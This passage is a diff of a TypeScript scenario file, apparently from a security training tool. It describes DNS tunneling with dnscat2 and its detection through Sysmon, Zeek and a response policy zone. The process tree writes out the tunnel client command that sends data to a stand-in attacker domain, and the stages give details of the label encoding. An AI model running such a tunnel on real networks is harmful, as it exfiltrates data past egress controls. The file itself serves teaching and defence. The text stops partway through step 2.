@@ -1,256 +1,159 @@
-import { DNS_TUNNELING_TELEMETRY } from './telemetry';
-import type { AttackScenario } from '../types';
 import type { RawScenarioStepGuideData } from '@/modules/scenarios/contracts';
+import type { AttackScenario } from '../types';
+import { DNS_TUNNELING_TELEMETRY } from './telemetry';
 
 export const scenario: AttackScenario = {
   id: 'dns-tunneling-exfil',
+  ownEventTexts: true,
+  affectedHost: { name: 'WKSTN-FIN-14', address: '10.10.44.14', os: 'Windows 11 workstation', kind: 'Target Workstation' },
   code: 'T1071.004',
-  name: 'IETF RFC 1035, Sysmon EID 22 & Unit 42 — Covert DNS Tunneling & Exfiltration DFIR',
-  shortSubtitle: 'Network & Web · Subdomain Entropy, Recursive NS/TXT Beacons, Sysmon EID 22 & RPZ Sinkholing',
+  name: 'DNS Tunneling: A File Leaves in the Names of 500 Questions',
+  shortSubtitle: 'dnscat2 0.07 on Windows · hexadecimal labels, TXT answers · Sysmon, Zeek and a response policy zone',
   category: 'NETWORK_WEB',
   severity: 'HIGH',
   primaryMitrePhase: 6,
   overview:
-    'In Covert DNS Tunneling & Exfiltration (MITRE ATT&CK T1071.004 and T1048.003), threat actors abuse an enterprise network’s permitted internal DNS resolution path to smuggle stolen data out—and receive command replies back—even when direct outbound web traffic is strictly blocked. Grounded in IETF RFC 1035 label constraints (63-octet labels, 253-character total FQDN), Microsoft Sysmon Event ID 22 process-level DNS telemetry, and Palo Alto Networks Unit 42 DNS tunneling analyses (including OilRig/APT34 campaigns), this DFIR walkthrough traces how encoded data is packed into unique subdomains, why Shannon entropy and cache-miss analytics in Zeek reliably unmask tunnels, and how DNS Response Policy Zones (RPZ) paired with strict outbound port 53/853 firewall controls shut down the covert channel.',
+    'A company blocks direct web access from its workstations. Asking the company resolver for a name still works everywhere. DNS tunneling uses this. A program writes data into the front part of a name, and the resolver carries the question to the name server of the attacker. The answer brings commands back. This scenario follows the public tool dnscat2 on one workstation: how bytes become a name, why Sysmon event 22 misses it, how a file of 42,992 bytes leaves in 500 questions, and how a response policy zone and one firewall rule close the way. How the tool reached the workstation is not covered.',
   specs: [
-    { term: 'MITRE TECHNIQUES', value: 'T1071.004 (DNS Protocol) · T1048.003 (Exfil Over Non-C2 Protocol)' },
-    { term: 'PROTOCOL BOUNDS', value: 'IETF RFC 1035 (<= 63 Octets/Label · <= 253 Chars Full FQDN)' },
-    { term: 'HOST TELEMETRY', value: 'Microsoft Sysmon Event ID 22 (DnsQuery -> Process Attribution)' },
-    { term: 'NETWORK TELEMETRY', value: 'Zeek dns.log (Shannon Entropy > 4.0 · TTL=0 · TXT/CNAME Spike)' },
-    { term: 'CONTAINMENT', value: 'DNS RPZ Sinkhole + Block Direct Workstation UDP/TCP 53 & DoT/DoH' },
-    { term: 'CASE STUDIES', value: 'Unit 42 DNS Tunneling Forensics & OilRig / APT34 Telemetry Patterns' },
+    { term: 'TOOL', value: 'dnscat2 0.07, public source code, encrypted by default' },
+    { term: 'NAME LIMITS', value: 'RFC 1035: 63 octets per label, 255 octets per name' },
+    { term: 'CAPACITY HERE', value: '86 bytes of data in a name of 228 characters below cdn-status.example' },
+    { term: 'HOST EVIDENCE', value: 'Sysmon events 1 and 3. Event 22 misses programs with their own DNS code' },
+    { term: 'NETWORK EVIDENCE', value: 'Zeek dns.log: many different, long names below one domain' },
+    { term: 'REPAIR', value: 'Response policy zone, and port 53 to the internet only for the resolver' },
   ],
   nodes: [
     {
-      id: 'wkstn_fin',
-      label: 'WKSTN-FIN-14',
-      sublabel: 'telemetry_sync.exe · PID 6248',
-      role: 'victim_host',
-      x: 10,
-      y: 28,
+      id: 'attacker_ns', label: 'Name server 198.51.100.77', sublabel: 'dnscat2 server', role: 'attacker', x: 88, y: 30,
       details: {
-        osOrType: 'Segmented Finance Workstation (10.10.44.14)',
-        pidOrPort: 'PID 6248 · No Direct HTTP Egress',
-        privilege: 'CORP\\m.reynolds (Standard User)',
-        artifacts: [
-          'Encodes staged files into 56-character hex/base32 subdomain labels',
-          'Emits rapid unique DNS queries captured by Sysmon Event ID 22',
-          'Polls TXT resource records for encoded response acknowledgements',
-        ],
-        description:
-          'Segmented corporate endpoint without direct Internet web egress, where a covert process encodes data into DNS lookup hostnames.',
+        osOrType: 'Name server that is responsible for cdn-status.example', pidOrPort: 'Port 53, UDP', privilege: 'Owner of the domain',
+        artifacts: ['Receives every question for a name below its domain', 'Decrypts the labels and puts the file together', 'Answers with TXT records that contain commands'],
+        description: 'It never contacts the company. It waits for questions and answers them.',
       },
     },
     {
-      id: 'dns_int',
-      label: 'DNS-INT-01 (Recursive)',
-      sublabel: 'Internal Resolver · 10.10.2.53',
-      role: 'dns_resolver',
-      x: 34,
-      y: 28,
+      id: 'resolver', label: 'DNS-INT-01', sublabel: '10.10.2.53 · company resolver', role: 'dns_resolver', x: 52, y: 30,
       details: {
-        osOrType: 'Enterprise Recursive DNS Resolver',
-        pidOrPort: 'UDP/TCP 53 · Uncached Forwarding',
-        privilege: 'Permitted Perimeter DNS Egress',
-        artifacts: [
-          'Cannot cache unique per-chunk subdomains (cache-hit ratio < 1%)',
-          'Iteratively forwards queries out to the domain’s external Authoritative NS',
-          'Enforces RPZ sinkhole rules once SOC activates containment',
-        ],
-        description:
-          'Legitimate internal DNS resolver unintentionally acting as a relay bridge for uncached high-entropy subdomain lookups.',
+        osOrType: 'Linux server with BIND 9.18', pidOrPort: 'Port 53, UDP and TCP', privilege: 'May ask name servers on the internet',
+        artifacts: ['Answers every computer of the company', 'Passes unknown names on to the responsible name server', 'From step 4 on: response policy zone rpz.corp.example'],
+        description: 'Carries the questions of the client to the outside. It is the only computer that talks to the attacker.',
       },
     },
     {
-      id: 'ext_ns',
-      label: 'Rogue Auth NS',
-      sublabel: 'ns1.cdn-metrics-sync.example',
-      role: 'attacker',
-      x: 60,
-      y: 28,
+      id: 'workstation', label: 'WKSTN-FIN-14', sublabel: '10.10.44.14 · finance', role: 'victim_host', x: 10, y: 30,
       details: {
-        osOrType: 'External Authoritative Name Server (198.51.100.77)',
-        pidOrPort: 'UDP/53 · Newly Observed Domain (4 Days)',
-        privilege: 'Attacker-Controlled DNS Authority',
-        artifacts: [
-          'Reassembles incoming hex/base32 subdomain chunks in sequence order',
-          'Returns TTL=0 TXT or CNAME records carrying encoded downstream replies',
-          'Completely exposed to passive DNS and Newly Observed Domain (NOD) tracking',
-        ],
-        description:
-          'External authoritative DNS server registered solely to harvest incoming subdomain labels and issue TXT control responses.',
+        osOrType: 'Windows 11 workstation of j.meyer', pidOrPort: 'Uses the resolver 10.10.2.53', privilege: 'Normal user. Direct web access is blocked, direct port 53 is open until step 4',
+        artifacts: ['C:\\Finance\\payments-q4.csv, 42,992 bytes', 'C:\\Users\\j.meyer\\AppData\\Local\\Temp\\dnscat2.exe', 'Sysmon with events 1, 3 and 22 enabled'],
+        description: 'The computer on which the tunnel client runs. Its normal programs ask for names through Windows.',
       },
     },
     {
-      id: 'zeek_soc',
-      label: 'Zeek + Sysmon 22',
-      sublabel: 'Entropy > 4.2 & Process Link',
-      role: 'firewall_siem',
-      x: 48,
-      y: 68,
+      id: 'client_proc', label: 'dnscat2.exe, PID 6120', sublabel: 'Tunnel client', role: 'process', x: 30, y: 30,
       details: {
-        osOrType: 'Passive DNS Analytics & Endpoint Telemetry Plane',
-        pidOrPort: 'Zeek dns.log + Sysmon EID 22 Correlation',
-        privilege: 'SOC Detection & Hunting Pipeline',
-        artifacts: [
-          'Measures leftmost-label Shannon entropy (4.41 bits/byte vs ~3.0 normal)',
-          'Flags 412 unique subdomains/min with high TXT ratio and TTL=0',
-          'Joins network apex domain directly to WKSTN-FIN-14 PID 6248',
-        ],
-        description:
-          'Combined network and host detection layer pairing statistical DNS entropy with endpoint process attribution.',
+        osOrType: 'dnscat2 0.07, client for Windows', pidOrPort: 'PID 6120, UDP source port 53412', privilege: 'Account CORP\\j.meyer, medium integrity',
+        artifacts: ['Option --dns domain=cdn-status.example,type=TXT', 'Own DNS packets, sent through its own UDP socket', 'Plain file content and session keys in its memory'],
+        description: 'Builds the names, sends the questions and carries out the commands that arrive in the answers.',
       },
     },
     {
-      id: 'rpz_sinkhole',
-      label: 'RPZ Sinkhole & FW Lock',
-      sublabel: 'Drop Domain + Deny Direct 53',
-      role: 'memory',
-      x: 86,
-      y: 44,
+      id: 'edge_fw', label: 'FW-EDGE-01', sublabel: 'Firewall at the internet link', role: 'server', x: 72, y: 72,
       details: {
-        osOrType: 'DNS Firewall (RPZ) & Egress UDP/TCP 53 Policy',
-        pidOrPort: 'Sinkhole 10.255.255.53 · Block Bypass 53/853',
-        privilege: 'Zero-Trust DNS Containment',
-        artifacts: [
-          'RPZ rule immediately redirects *.cdn-metrics-sync.example to local sinkhole',
-          'Perimeter firewall blocks direct workstation UDP/53, TCP/53, and DoT/DoH bypasses',
-          'Prevents unauthorized covert channels while preserving full resolver visibility',
-        ],
-        description:
-          'Hardened DNS defense architecture combining Response Policy Zones with mandatory internal resolver egress enforcement.',
+        osOrType: 'Linux firewall', pidOrPort: 'Rules for outbound traffic', privilege: 'Between the company and the internet',
+        artifacts: ['Allows DNS-INT-01 to use port 53 to the internet', 'Until step 4: port 53 is also open for all other computers', 'From step 4 on: drops port 53 and port 853 of all other computers', 'Log prefix DNS-DENY'],
+        description: 'Blocks direct web access from the beginning. From step 4 on no computer can go around the resolver and its rules.',
+      },
+    },
+    {
+      id: 'sensors', label: 'Sysmon, Zeek, SIEM', sublabel: 'Host log and network sensor', role: 'firewall_siem', x: 40, y: 72,
+      details: {
+        osOrType: 'Sysmon on the workstation, Zeek in front of the resolver and at the internet link', pidOrPort: 'Sysmon events, dns.log, conn.log', privilege: 'Read only',
+        artifacts: ['Event 3: dnscat2.exe talks to port 53', 'dns.log: 500 names of 228 characters below one domain', 'No event 22 for these names'],
+        description: 'Each source shows one part. Together they name the program, the computer and the domain.',
       },
     },
   ],
   processTree: [
     {
-      pid: 1420,
-      ppid: 680,
-      name: 'svchost.exe (Dnscache · Windows DNS Client)',
-      commandLine: 'C:\\Windows\\System32\\svchost.exe -k NetworkService -p -s Dnscache',
-      user: 'NT AUTHORITY\\NETWORK SERVICE',
-      integrity: 'SYSTEM',
-      status: 'normal',
-      activeFromStage: 1,
+      pid: 4320, ppid: 1012, name: 'userinit.exe', commandLine: 'C:\\Windows\\System32\\userinit.exe', user: 'CORP\\j.meyer', integrity: 'Medium', status: 'normal', activeFromStage: 1,
+      apiCalls: ['Starts the desktop after the logon and then ends'],
+    },
+    {
+      pid: 4408, ppid: 4320, name: 'explorer.exe', commandLine: 'C:\\Windows\\explorer.exe', user: 'CORP\\j.meyer', integrity: 'Medium', status: 'normal', activeFromStage: 1,
+      apiCalls: ['Desktop of the user, from which the programs below were started'],
+    },
+    {
+      pid: 6120, ppid: 4408, name: 'dnscat2.exe (tunnel client)', commandLine: 'dnscat2.exe --dns domain=cdn-status.example,type=TXT', user: 'CORP\\j.meyer', integrity: 'Medium', status: 'malicious', activeFromStage: 1,
       apiCalls: [
-        'DnsQuery_W() -> Forwards uncached unique subdomain queries to DNS-INT-01',
-        'Sysmon Event ID 22 logs caller process identity before Dnscache dispatch',
+        'DnsQueryConfig() reads the address of the resolver from the Windows settings',
+        'encryptor_encrypt_buffer() encrypts the packet, then each byte is written as two hexadecimal characters',
+        'sendto() sends the finished DNS packet to 10.10.2.53, port 53. DnsQuery is never called',
       ],
       memoryBlocks: [
         {
-          address: '0x000001D840100000',
-          section: 'Staging Buffer · Encoded 56-Char Hex Subdomain Labels',
-          permissions: 'RW-',
-          size: '64 KB',
-          status: 'shellcode',
-          description:
-            'In-memory chunking buffer inside telemetry_sync.exe slicing sensitive records into RFC 1035-compliant 56-character hex labels prior to DnsQuery_W calls.',
-          hexPreview: '34 61 39 66 32 63 38 65 31 62 37 64 33 61 30 34  4a9f2c8e1b7d3a04',
+          address: '0x000000000295A048', section: 'Heap · outgoing_buffer of the command session', permissions: 'RW-', size: '64 KB', status: 'vulnerable',
+          description: 'Beginning of the file payments-q4.csv in plain form. The client loads the whole file before it sends the first piece. Pieces that were sent stay here until the session ends (why it matters: this proves which data left, although the network record is encrypted).',
+          hexPreview: '69 6E 76 6F 69 63 65 3B 73 75 70 70 6C 69 65 72  invoice;supplier',
         },
         {
-          address: '0x000001D840180000',
-          section: 'Dnscache Table · High-Entropy Uncached TXT Lookups (TTL=0)',
-          permissions: 'RW-',
-          size: '48 KB',
-          status: 'patched',
-          description:
-            'Windows DNS client resolver cache exhibiting 99.6% miss rate and zero-second TTL TXT responses from cdn-metrics-sync.example.',
-          hexPreview: '54 58 54 3D 76 3D 6F 6B 3B 73 65 71 3D 30 34 33  TXT=v=ok;seq=043',
+          address: '0x00000000028F3C60', section: 'Heap · encryptor_t, field my_write_key', permissions: 'RW-', size: '4 KB', status: 'injected',
+          description: 'First 16 of 32 bytes of the key that encrypts the packets of the client. The value is invented. Together with a network record it makes the names readable again (why it matters: the key exists only as long as the process runs).',
+          hexPreview: 'B1 4E 07 9C D2 65 3A F8 11 C9 7E 50 A4 2B E6 83  .N...e:...~P.+..',
         },
         {
-          address: '0x000001D840220000',
-          section: 'Post-RPZ Hardened State · Sinkhole 10.255.255.53 & Egress Lock',
-          permissions: 'R--',
-          size: '32 KB',
-          status: 'clean',
-          description:
-            'DNS Response Policy Zone enforcement returning sinkhole IP 10.255.255.53 for blocked apex domains while firewall denies direct port 53/853 egress.',
-          hexPreview: '52 50 5A 5F 53 49 4E 4B 48 4F 4C 45 5F 44 52 4F  RPZ_SINKHOLE_DRO',
+          address: '0x00000000028E1530', section: 'Heap · domain of the DNS driver', permissions: 'RW-', size: '4 KB', status: 'injected',
+          description: 'Beginning of the text cdn-status.example, which the driver appends to every name (why it matters: the domain can be found here even when the command line was not recorded).',
+          hexPreview: '63 64 6E 2D 73 74 61 74 75 73 2E 65 78 61 6D 70  cdn-status.examp',
         },
       ],
     },
     {
-      pid: 6248,
-      ppid: 3912,
-      name: 'telemetry_sync.exe (Covert DNS Tunnel Client · Sysmon 22 Caught)',
-      commandLine: 'C:\\ProgramData\\SyncCache\\telemetry_sync.exe --interval 1200ms',
-      user: 'CORP\\m.reynolds',
-      integrity: 'Medium',
-      status: 'malicious',
-      activeFromStage: 1,
-      apiCalls: [
-        'DnsQuery_W("4a9f2c8e...s14.cdn-metrics-sync.example", DNS_TYPE_TEXT)',
-        'Flagged by Sysmon EID 22 + Zeek Shannon Entropy (> 4.2 bits/byte)',
-      ],
+      pid: 7764, ppid: 4408, name: 'OUTLOOK.EXE (for comparison)', commandLine: '"C:\\Program Files\\Microsoft Office\\root\\Office16\\OUTLOOK.EXE"', user: 'CORP\\j.meyer', integrity: 'Medium', status: 'normal', activeFromStage: 2,
+      apiCalls: ['Asks for mail.corp.example through the Windows DNS functions, so Sysmon writes event 22'],
     },
   ],
   stages: [
     {
-      index: 1,
-      title: 'RFC 1035 Subdomain Chunking & Sysmon Event ID 22 Process Attribution',
-      subtitle: 'Encoding Stolen Data Into 63-Octet DNS Labels From an Isolated Endpoint',
-      description:
-        'Blocked from direct web egress, telemetry_sync.exe (PID 6248) encodes staged records into unique 56-character hex subdomain labels—immediately attributed to the exact process by Sysmon Event ID 22.',
-      mitreTacticPhase: 6,
-      mitreTechniqueId: 'T1071.004',
-      mitreTechniqueName: 'Application Layer Protocol: DNS (RFC 1035 Encoding)',
-      activeNodeIds: ['wkstn_fin', 'dns_int', 'zeek_soc'],
-      compromisedNodeIds: ['wkstn_fin'],
+      index: 1, title: 'Bytes Become a Domain Name', subtitle: 'Encrypt, write as hexadecimal text, cut into labels',
+      description: 'dnscat2.exe starts on WKSTN-FIN-14. After the key exchange it encrypts each message, writes it with the characters 0 to 9 and a to f, and sets a dot after 60 characters. The domain cdn-status.example stands at the end. The first question already has 167 characters.',
+      mitreTacticPhase: 6, mitreTechniqueId: 'T1132.001', mitreTechniqueName: 'Data Encoding: Standard Encoding',
+      activeNodeIds: ['workstation', 'client_proc', 'resolver'], compromisedNodeIds: ['client_proc', 'attacker_ns'],
       keySpecs: [
-        { term: 'RFC 1035 LIMIT', value: 'Max 63 Octets per Subdomain Label · 253 Chars Full Name' },
-        { term: 'HOST EVIDENCE', value: 'Sysmon Event ID 22 Links QueryName to Exact Process Image' },
-        { term: 'ENCODING FOOTPRINT', value: 'Fixed-Length Hex/Base32 Prefixes With Sequence Counters' },
+        { term: 'LIMITS', value: '63 octets per label, 255 octets per name (RFC 1035)' },
+        { term: 'CODING', value: 'Two characters per byte, so half of the space is lost' },
+        { term: 'LARGEST NAME', value: '60 + 60 + 60 + 26 characters and the domain, 228 in total' },
       ],
     },
     {
-      index: 2,
-      title: 'Recursive Resolver Forwarding to External Authoritative NS & TXT Replies',
-      subtitle: 'Abusing Permitted Internal DNS Recursion as an Uncached Bidirectional Bridge',
-      description:
-        'Because every subdomain label is unique and carries TTL=0, internal resolver DNS-INT-01 cannot cache lookups and forwards each query to ns1.cdn-metrics-sync.example, which replies inside TXT records.',
-      mitreTacticPhase: 6,
-      mitreTechniqueId: 'T1048.003',
-      mitreTechniqueName: 'Exfiltration Over Unencrypted Non-C2 Protocol (Recursive DNS)',
-      activeNodeIds: ['wkstn_fin', 'dns_int', 'ext_ns'],
-      compromisedNodeIds: ['wkstn_fin', 'ext_ns'],
+      index: 2, title: 'The Client Asks Without Windows', subtitle: 'Event 22 stays silent, event 3 does not',
+      description: 'The client builds its own DNS packet and sends it to the company resolver. Sysmon event 22 sees only questions through the Windows functions, so it has no entry for these names. Event 3 names the process and port 53.',
+      mitreTacticPhase: 6, mitreTechniqueId: 'T1071.004', mitreTechniqueName: 'Application Layer Protocol: DNS',
+      activeNodeIds: ['workstation', 'client_proc', 'resolver', 'sensors'], compromisedNodeIds: ['client_proc', 'attacker_ns'],
       keySpecs: [
-        { term: 'RELAY PATH', value: 'WKSTN-FIN-14 -> DNS-INT-01 -> External Authoritative NS' },
-        { term: 'DOWNLINK CHANNEL', value: 'TXT & CNAME Records With TTL=0 Prevent Resolver Caching' },
-        { term: 'EGRESS BYPASS', value: 'Works Even When Direct HTTP/HTTPS Is Denied at Perimeter' },
+        { term: 'EVENT 22', value: 'Only for programs that use the DnsQuery functions' },
+        { term: 'EVENT 3', value: 'dnscat2.exe to 10.10.2.53, UDP port 53. Disabled by default' },
+        { term: 'COMPARISON', value: 'OUTLOOK.EXE asks through Windows and appears in event 22' },
       ],
     },
     {
-      index: 3,
-      title: 'Zeek Statistical Detection: Shannon Entropy > 4.2, Label Length & NOD Correlation',
-      subtitle: 'Why Mathematical DNS Telemetry Exposes Tunnels Regardless of Encoding Scheme',
-      description:
-        'Zeek passive DNS analytics flag cdn-metrics-sync.example for 4.41 bits/byte Shannon entropy, 412 unique subdomains per minute, 99.6% cache misses, heavy TXT ratio, and Newly Observed Domain age.',
-      mitreTacticPhase: 6,
-      mitreTechniqueId: 'T1071.004',
-      mitreTechniqueName: 'Statistical DNS Tunneling Detection (Entropy & Volume)',
-      activeNodeIds: ['dns_int', 'ext_ns', 'zeek_soc'],
-      compromisedNodeIds: ['wkstn_fin', 'ext_ns'],
+      index: 3, title: 'A TXT Answer Asks for a File, 500 Names Carry It', subtitle: 'The resolver does the transport',
+      description: 'DNS-INT-01 passes each new name on to 198.51.100.77. An answer brings the command DOWNLOAD. The client reads payments-q4.csv and sends it in 500 questions. Zeek records every name.',
+      mitreTacticPhase: 7, mitreTechniqueId: 'T1041', mitreTechniqueName: 'Exfiltration Over C2 Channel',
+      activeNodeIds: ['client_proc', 'resolver', 'attacker_ns', 'sensors'], compromisedNodeIds: ['client_proc', 'attacker_ns', 'workstation'],
       keySpecs: [
-        { term: 'SHANNON ENTROPY', value: '4.41 bits/byte vs ~2.7–3.2 for Natural Business Hostnames' },
-        { term: 'VOLUME ANOMALY', value: '412 Unique Subdomains / 60s (99.6% Cache Miss Ratio)' },
-        { term: 'DOMAIN REPUTATION', value: 'Newly Observed Domain (4 Days Old) + High TXT Proportion' },
+        { term: 'COMMAND', value: 'TXT answer with 104 hexadecimal characters' },
+        { term: 'FILE', value: '42,992 bytes + 8 bytes header = 500 × 86 bytes' },
+        { term: 'DETECTION', value: 'Different names per domain, their length, and the record type' },
       ],
     },
     {
-      index: 4,
-      title: 'DNS RPZ Sinkholing & Mandatory Internal Resolver Egress Enforcement',
-      subtitle: 'Breaking the Covert Channel in Milliseconds & Closing Direct Port 53/853 Bypasses',
-      description:
-        'Defenders deploy an RPZ sinkhole rule for *.cdn-metrics-sync.example on DNS-INT-01, block direct workstation UDP/53, TCP/53, and DoT/DoH egress at the firewall, and isolate WKSTN-FIN-14.',
-      mitreTacticPhase: 7,
-      mitreTechniqueId: 'T1071.004',
-      mitreTechniqueName: 'DNS Firewall (RPZ) Sinkholing & Egress Filtering',
-      activeNodeIds: ['dns_int', 'zeek_soc', 'rpz_sinkhole'],
-      compromisedNodeIds: ['ext_ns'],
+      index: 4, title: 'The Resolver Refuses the Domain', subtitle: 'First save the memory, then close both ways',
+      description: 'The responders save the memory of PID 6120. Then DNS-INT-01 answers all names below cdn-status.example with NXDOMAIN and no longer asks outside. FW-EDGE-01 drops DNS from every computer except the resolver.',
+      mitreTacticPhase: 6, mitreTechniqueId: 'T1071.004', mitreTechniqueName: 'Application Layer Protocol: DNS',
+      activeNodeIds: ['workstation', 'client_proc', 'resolver', 'edge_fw'], compromisedNodeIds: ['client_proc', 'attacker_ns'],
       keySpecs: [
-        { term: 'RPZ SINKHOLE', value: '*.cdn-metrics-sync.example -> Local Sinkhole 10.255.255.53' },
-        { term: 'EGRESS POLICY', value: 'Deny Direct Workstation UDP/53, TCP/53, TCP/853 & Public DoH' },
-        { term: 'IR FOLLOW-UP', value: 'Isolate WKSTN-FIN-14, Inspect Staging Buffer & Audit Accessed Files' },
+        { term: 'POLICY ZONE', value: 'Two entries: the domain and *.cdn-status.example' },
+        { term: 'OPTION', value: 'qname-wait-recurse no, otherwise the question still goes out' },
+        { term: 'FIREWALL', value: 'Port 53 to the internet only for DNS-INT-01, port 853 closed' },
       ],
     },
   ],
@@ -260,76 +163,68 @@ export const scenario: AttackScenario = {
 export const stepGuide: RawScenarioStepGuideData = {
   scenarioId: 'dns-tunneling-exfil',
   briefing: {
-    headline: 'Covert DNS Tunneling & Exfiltration (T1071.004): RFC 1035 Packing, Sysmon EID 22 & RPZ Sinkholing',
+    headline: 'DNS Tunneling: The Question Itself Is the Parcel',
     storyAnalogy:
-      'Imagine a walled coastal fortress where every outgoing cargo ship is blocked by a tall stone seawall. Trapped inside, a rogue clerk slices private harbor ledger sheets into tiny scrambled slips, ties each slip onto carrier pigeons disguised as routine harbor address inquiries, and sends them through the central postmaster tower straight out to an offshore lighthouse that flashes coded replies back—until the coastguard watchtower notices the impossibly gibberish scroll labels, traces which indoor desk is launching the pigeons, and drops an emerald harbor net over the rogue offshore island.',
+      'A boat yard guards the drawing of its new boat. No parcel may leave. Only question cards go out, and a trusted messenger house carries them to any address. A helper lays a coded piece of the drawing on the front part of a card. The red end is the address of a stranger. The messenger reads only the address, delivers the card and brings it back with an answer. Card after card, the whole drawing leaves the yard.',
     plainSummary:
-      'In this scenario (T1071.004, Covert DNS Tunneling & Data Exfiltration) from WKSTN-FIN-14 through DNS-INT-01, a compromised endpoint smuggles staged files past web proxies along one continuous intrusion path using everyday DNS lookups. First, the implant slices stolen data into high-entropy hexadecimal subdomain labels attributed by Sysmon Event ID 22, then relays those unique uncached queries through the corporate recursive resolver to a rogue authoritative server returning TXT command replies, then triggers Zeek Shannon-entropy and Newly Observed Domain detection alerts, and finally gets severed by DNS Response Policy Zone sinkholing and outbound port 53/853 egress locks. Steps #1 through #4 trace each endpoint, resolver, and perimeter telemetry handoff, while the Memory Forensics section compares high-entropy tunnel query buffers against normal low-entropy enterprise DNS traffic.',
+      'In this scenario (MITRE T1071.004, DNS tunneling) a program on a workstation hides data in the names of DNS questions, then the company resolver carries these questions to the name server of the attacker, and TXT records (answers that contain free text) bring commands back. DNS is the service that finds the address for a name, so almost every network lets these questions pass. Steps #1 to #3 show how a name is built, why one Windows log misses it, and how a file leaves in 500 questions. Step #4 closes the way with a response policy zone (a list of names that the resolver refuses) and a firewall rule. The memory section compares the encrypted names with the plain file in the memory of the client, PID 6120.',
     diagramTopologySummary:
-      'Five-node endpoint-to-perimeter chain connecting WKSTN-FIN-14 (PID 6248), internal recursive resolver DNS-INT-01, external authoritative server ns1.cdn-metrics-sync.example, Zeek + Sysmon EID 22 analytics, and the hardened RPZ Sinkhole & Egress Firewall posture.',
+      'Six nodes: the workstation WKSTN-FIN-14, its process dnscat2.exe with PID 6120, the company resolver DNS-INT-01, the firewall FW-EDGE-01, the name server 198.51.100.77 of the attacker, and the sensors Sysmon and Zeek.',
     documentedAdvisory:
-      'Grounded in IETF RFC 1035 domain name specifications, Microsoft Sysmon Event ID 22 documentation, and Palo Alto Networks Unit 42 DNS tunneling / OilRig (APT34) DFIR studies.',
+      'Based on RFC 1035, the source code of dnscat2 0.07, the documentation of Sysmon, Zeek and BIND, CISA advisory AA24-249A and MITRE ATT&CK.',
   },
   steps: [
     {
-      stepNumber: 1,
-      mitreId: 'T1071.004',
-      plainTitle: 'RFC 1035 Subdomain Chunking & Sysmon Event ID 22 Process Attribution',
+      stepNumber: 1, mitreId: 'T1132.001', plainTitle: 'Bytes Become a Domain Name',
       storyAnalogy:
-        'At a dim desk inside the walled harbor, a rogue clerk cuts secret ledger pages into tiny equal-length scrambled paper strips small enough to fit inside carrier-pigeon leg capsules—unaware that a blue overhead skylight lens logs exactly which clerk’s desk launches every bird.',
+        'In the workshop the helper lays the drawing into a press. The plate comes down, and the boat turns into dark and light bars. The sheet is also cut, because the free field of a card takes only small pieces. The helper lays the three pieces on the card, right beside the red address.',
       simpleExplanation:
-        'Because IETF RFC 1035 (the foundational Internet specification defining how domain names are structured) caps every subdomain label at 63 characters and an entire domain name at 253 characters, DNS tunneling clients slice files into fixed-length encoded chunks (usually Hex or Base32 strings) prepended to an attacker-owned parent domain. On Windows endpoints, Microsoft Sysmon Event ID 22 (the kernel-assisted telemetry record capturing every DNS lookup together with the originating executable path and Process ID) immediately proves which specific binary generated those abnormal queries.',
+        'A domain name consists of parts with dots between them, called labels (in www.shop.example the labels are www, shop and example). The owner of a domain may invent any label in front of it. So a program can write its data there, as long as it uses permitted characters and keeps to the length limits. The name then looks strange, but it is a valid name, and the resolver passes it on like any other.',
       howItWorksInPractice:
-        'On segmented workstation WKSTN-FIN-14 (10.10.44.14), outbound web proxies and direct HTTP/HTTPS connections are blocked, but standard internal DNS resolution remains open so corporate applications can function. Malicious binary C:\\ProgramData\\SyncCache\\telemetry_sync.exe (PID 6248) reads staged finance files, encodes sequential 28-byte slices into 56-character hexadecimal labels, and calls DnsQuery_W(). Without Sysmon Event ID 22, network defenders only see queries arriving at DNS-INT-01 from WKSTN-FIN-14’s IP address without knowing which process emitted them. With Event ID 22 enabled, DFIR analysts immediately link the high-entropy lookup burst to an unsigned binary running out of C:\\ProgramData\\SyncCache.',
+        'dnscat2 first exchanges public keys. Then it encrypts each message (Salsa20 with session keys) and writes every byte as two hexadecimal characters (digits 0 to 9 and letters a to f). After 60 characters it sets a dot, which keeps each label below the limit of 63 octets in RFC 1035. The first question carries 73 bytes, among them the public key of the client. Its name has 167 characters. With the domain cdn-status.example the largest packet has 103 bytes. 17 of them are header, signature, counter and sequence numbers, so 86 bytes remain for data. That gives labels of 60, 60, 60 and 26 characters and a name of 228 characters.',
       diagramAlignment:
-        'Follow Step #1 / Link #1 as Node 1 (WKSTN-FIN-14 PID 6248) encodes chunks and dispatches lookups toward Node 2 (DNS-INT-01) while Node 4 (Zeek + Sysmon 22) records process lineage.',
+        'Step #1: arrow 1 leads from the workstation to the process dnscat2.exe. Arrow 2 leads from the process to DNS-INT-01 and carries the first long name.',
       detectionAndEvidence:
-        'Enable Sysmon Event ID 22 across endpoints and hunt for non-browser binaries emitting high volumes of long, unique subdomain queries under a single apex domain.',
+        'Sysmon event 1 shows the command line with the option --dns and the domain. Zeek dns.log shows the full name in the field query. A name with several labels of exactly 60 hexadecimal characters is typical for this tool. Other tunnel tools use other alphabets.',
     },
     {
-      stepNumber: 2,
-      mitreId: 'T1048.003',
-      plainTitle: 'Recursive Resolver Forwarding to External Authoritative NS & TXT Replies',
+      stepNumber: 2, mitreId: 'T1071.004', plainTitle: 'The Client Asks Without Windows',
       storyAnalogy:
-        'Each carrier pigeon flies first to the trusted central harbor postmaster tower; because the postmaster has never seen those bizarre scrambled street names before, it dutifully relays every pigeon across the seawall to the rogue offshore lighthouse, which flashes coded lantern replies back.',
+        'At the entrance a guard keeps a register of all questions. A colleague shows a card at the desk, the guard pushes the red knob, and one flag goes up. Later the helper walks past the desk and lays a coded card straight into the blue tray. Two cards lie in the tray, but only one flag is up.',
       simpleExplanation:
-        'A DNS tunnel rarely needs direct Internet access from the compromised workstation: it leverages the organization’s own recursive DNS resolver (the internal server responsible for looking up external domain names on behalf of staff computers). Because every encoded subdomain string is unique and the attacker’s external authoritative name server (the Internet server officially designated to answer queries for that domain) returns TTL=0 (Time To Live of zero seconds, prohibiting caching), the internal resolver dutifully ferries data in both directions using outbound subdomain labels and inbound TXT or CNAME records.',
+        'Most programs do not build DNS questions themselves. They ask Windows, and Windows asks the resolver (the company server that finds the address for a name). A log that sits in Windows sees all of these questions. A program can also build the packet itself and send it directly to the resolver. Then the log in Windows notices nothing, but the network still sees the packet.',
       howItWorksInPractice:
